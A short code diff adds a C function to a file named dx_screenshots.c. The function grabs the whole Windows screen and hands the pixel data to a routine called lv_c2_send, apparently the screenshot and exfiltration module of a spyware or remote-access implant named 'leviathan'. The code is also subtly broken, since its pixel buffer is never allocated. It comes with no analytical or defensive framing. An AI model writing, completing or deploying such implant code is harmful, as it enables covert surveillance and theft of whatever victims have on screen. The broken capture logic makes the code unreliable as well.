@@ -1,1 +1,2 @@
-// dx_screenshots.c 
+#include "../include/leviathan.h"
+void dx_screenshots(void){HDC hdc=GetDC(NULL);int w=GetSystemMetrics(SM_CXSCREEN);int h=GetSystemMetrics(SM_CYSCREEN);HBITMAP bmp=CreateCompatibleBitmap(hdc,w,h);HDC mdc=CreateCompatibleDC(hdc);SelectObject(mdc,bmp);BitBlt(mdc,0,0,w,h,hdc,0,0,SRCCOPY);BITMAPINFO bi={sizeof(BITMAPINFOHEADER),w,-h,1,32,BI_RGB};u8*px=NULL;HBITMAP old=(HBITMAP)SelectObject(mdc,bmp);GetDIBits(mdc,bmp,0,h,px,&bi,DIB_RGB_COLORS);if(px)lv_c2_send(px,w*h*4);SelectObject(mdc,old);DeleteDC(mdc);DeleteObject(bmp);ReleaseDC(NULL,hdc);}
